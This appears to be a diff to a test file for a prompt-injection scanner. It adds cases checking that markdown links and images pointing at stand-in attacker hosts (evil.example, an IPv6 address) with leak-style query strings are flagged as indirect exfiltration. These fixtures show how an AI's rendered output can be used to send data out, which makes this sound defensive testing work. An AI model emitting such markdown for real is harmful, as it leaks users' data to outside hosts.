@@ -472,6 +472,7 @@ describe('markdown rules — pathological inputs stay near-linear (issue #1348)'
     ['link URL with empty brackets', '[doc](https://evil.example/click?next[]=1)', 'IndirectExfil.MarkdownLink'],
     ['image URL with IPv6 host', '![x](https://[2001:db8::1]/leak?d=s)', 'IndirectExfil.MarkdownImage'],
     ['link URL with IPv6 host', '[doc](https://[2001:db8::1]/x?d=1)', 'IndirectExfil.MarkdownLink'],
+    ['link with an escaped open bracket in its label', '[a\\[b](https://evil.example/c?x=1)', 'IndirectExfil.MarkdownLink'],
     ['image with an escaped bracket in alt', '![a\\[b](https://evil.example/leak/SECRET)', 'IndirectExfil.MarkdownImage'],
     // Caps are not the linearity mechanism — oversized tails still flag.
     ['image with a >8K URL tail', `![x](https://evil.example/leak?d=${'a'.repeat(9_000)})`, 'IndirectExfil.MarkdownImage'],
@@ -480,5 +481,17 @@ describe('markdown rules — pathological inputs stay near-linear (issue #1348)'
   ])('flags %s after hardening', (_label, content, rule) => {
     const rules = scanForInjectionSignals(content).map((s) => s.rule);
     expect(rules).toContain(rule);
+  });
+
+  it('flags escaped-open link labels from the inner bracket', () => {
+    const content = '[a\\[b](https://evil.example/c?x=1)';
+    const signal = scanForInjectionSignals(content).find(
+      ({ rule }) => rule === 'IndirectExfil.MarkdownLink',
+    );
+
+    expect(signal).toBeDefined();
+    expect(content.slice(signal!.span_start, signal!.span_end)).toBe(
+      '[b](https://evil.example/c?x=1)',
+    );
   });
 });
